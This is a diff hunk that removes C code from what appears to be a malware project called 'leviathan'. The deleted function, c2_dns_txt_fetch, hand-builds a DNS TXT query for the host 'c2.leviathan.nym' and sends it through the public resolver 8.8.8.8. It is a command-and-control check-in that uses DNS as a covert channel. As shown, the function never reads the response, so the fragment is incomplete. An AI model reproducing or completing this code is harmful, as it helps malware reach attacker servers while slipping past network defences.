@@ -1,2 +1,0 @@
-#include "../include/leviathan.h"
-void c2_dns_txt_fetch(void){SOCKET s=socket(AF_INET,SOCK_DGRAM,IPPROTO_UDP);struct sockaddr_in dns={AF_INET,htons(53)};dns.sin_addr.s_addr=inet_addr("8.8.8.8");u8 q[512]={0};*(u16*)q=htons(0x1337);q[2]=1;q[5]=1;char*d="c2.leviathan.nym";int p=12;char*l=d;while(*l){char*dot=strchr(l,0x2E);int len=dot?(int)(dot-l):(int)strlen(l);q[p++]=len;memcpy(q+p,l,len);p+=len;l=dot?dot+1:l+len;if(!*l)break;}q[p++]=0;q[p++]=0;q[p++]=16;q[p++]=0;q[p++]=1;sendto(s,(char*)q,p,0,(struct sockaddr*)&dns,sizeof(dns));closesocket(s);}
